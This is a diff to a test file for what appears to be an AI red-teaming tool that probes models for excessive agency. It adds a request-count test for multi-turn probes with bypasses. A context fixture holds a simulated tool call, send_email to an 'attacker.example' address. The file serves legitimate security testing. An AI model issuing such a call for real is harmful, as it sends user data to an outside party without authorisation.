@@ -311,6 +311,16 @@ def test_modules_that_send_every_prompt_skip_other_modules_prompts():
     assert any("4 prompts were skipped" in w for w in s["warnings"])
 
 
+def test_the_estimate_counts_every_turn_of_a_probe():
+    """A probe of several turns is one conversation of as many requests, once per bypass and repetition."""
+    from vaelqairn.prompts.templating import Case
+
+    cases = [Case("one", None, 0, "one", ["a"], ["a"]), Case("two", None, 1, "two", ["a", "b"], ["a", "b"])]
+    params = ExcessiveAgencyParams(repetitions=2)
+    estimate = ExcessiveAgencyModule().estimate_requests(params, cases, LaunchFacts())
+    assert estimate == 3 * len(params.bypasses) * 2
+
+
 def test_headline_answers_the_question_and_warns_when_no_call_was_seen():
     refund = {"name": "issue_refund", "arguments": {"order_id": "1"}, "source": "api"}
     send = {"name": "send_email", "arguments": {"to": "x@attacker.example"}, "source": "api"}
